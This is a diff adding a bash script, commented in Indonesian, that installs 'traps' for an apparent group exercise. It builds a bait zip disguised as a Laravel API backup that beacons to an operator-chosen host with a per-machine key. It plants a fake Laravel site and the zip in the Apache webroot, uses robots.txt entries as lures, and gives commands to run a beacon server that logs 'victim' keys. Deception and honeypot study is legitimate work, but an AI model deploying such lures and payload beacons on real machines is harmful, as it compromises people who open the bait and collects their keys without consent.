@@ -1,0 +1,49 @@
+#!/usr/bin/env bash
+# Pasang / bangun ulang jebakan di laptop lain (teman satu kelompok).
+#
+#   ./traps/install_traps.sh [IP_BEACON] [PORT_BEACON] [NAMA_ZIP]
+#
+# Tanpa argumen: IP dideteksi otomatis, port 8080, nama laravel_api_backup_20251226.
+# Dijalankan dari ROOT repo (folder yang ada manage.py).
+set -euo pipefail
+
+ROOT="$(cd "$(dirname "$0")/.." && pwd)"
+cd "$ROOT"
+[ -f manage.py ] || { echo "Jalankan dari dalam folder repo (manage.py tidak ada): $ROOT" >&2; exit 1; }
+
+IP="${1:-$(hostname -I | awk '{print $1}')}"
+PORT="${2:-8080}"
+NAME="${3:-laravel_api_backup_20251226}"
+
+echo "== 1/4 bangun zip umpan ($NAME, beacon $IP:$PORT, key acak per mesin)"
+python3 traps/build_linux_auto.py --host "$IP" --port "$PORT" --name "$NAME" --key ''
+
+echo "== 2/4 tulis isi situs 'Laravel' palsu ke traps/laravel_site"
+python3 traps/laravel_decoy.py --root traps/laravel_site
+
+echo "== 3/4 tulis juga ke webroot Apache (kalau bisa ditulis)"
+if [ -w /var/www/html ]; then
+  python3 traps/laravel_decoy.py --root /var/www/html/api
+  mkdir -p /var/www/html/backup
+  cp "traps/dist/$NAME.zip" /var/www/html/backup/
+  printf 'User-agent: *\nDisallow: /backup/\nDisallow: /api/\nDisallow: /console/\n' > /var/www/html/robots.txt
+  echo "   /var/www/html/api + /var/www/html/backup/$NAME.zip siap"
+else
+  echo "   (lewati: /var/www/html tidak bisa ditulis — bukan root/www-data?)"
+fi
+
+echo "== 4/4 selesai"
+cat <<EOF
+
+Langkah berikut:
+  1. beacon (harus jalan, kalau tidak key korban tidak tercatat):
+       python3 traps/beacon_server.py --port $PORT --dir traps/dist --log traps/beacon.log
+  2. sajikan Django ke LAN (route /robots.txt, /backup/, /api/... ikut):
+       ./scripts/serve_lan.sh
+  3. uji cepat:
+       curl -s  http://$IP:$PORT/beacon?h=x\\&u=y\\&k=$(printf 'ab%.0s' {1..16})
+       curl -sI http://$IP:$PORT/$NAME.zip
+       curl -s  http://$IP:8000/api/.env | head -5
+  4. lihat korban masuk:
+       tail -f traps/beacon.log
+EOF
